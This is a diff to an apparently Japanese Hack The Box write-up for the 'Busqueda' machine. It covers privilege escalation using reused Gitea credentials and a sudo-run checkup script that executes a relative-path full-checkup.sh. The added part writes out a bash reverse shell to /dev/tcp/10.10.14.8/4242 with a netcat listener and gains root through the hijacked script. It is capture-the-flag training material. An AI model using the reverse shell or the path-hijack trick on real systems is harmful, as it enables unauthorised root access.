@@ -247,4 +247,25 @@ svc@busqueda:~$ sudo /usr/bin/python3 /opt/scripts/system-checkup.py docker-insp
 
 "GITEA__database__USER=gitea","GITEA__database__PASSWD=yuiu1hoiu4i5ho1uh"
 
-administ
+administrator/yuiu1hoiu4i5ho1uh でgiteaにログインできる。
+
+scripts/system-checkup.pyを見ると、
+full-checkupアクションは、カレントディレクトリの'full-checkup.sh'を実行することがわかる。
+
+あとは、リバースシェルをsystem-checkup.py に叩かせるようにすればrootがとれる
+
+```local
+lqq(kali?kali)-[~/htb/busqueda/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection]
+mq$ nc -lnvp 4242
+```
+
+```victim
+svc@busqueda:~/tmp$ vi full-checkup.sh
+svc@busqueda:~/tmp$ cat full-checkup.sh
+#!/bin/bash
+/bin/bash -l > /dev/tcp/10.10.14.8/4242 0<&1 2>&1
+svc@busqueda:~/tmp$ chmod +x full-checkup.sh
+svc@busqueda:~/tmp$ ls
+full-checkup.sh
+svc@busqueda:~/tmp$ sudo /usr/bin/python3 /opt/scripts/system-checkup.py full-checkup
+```
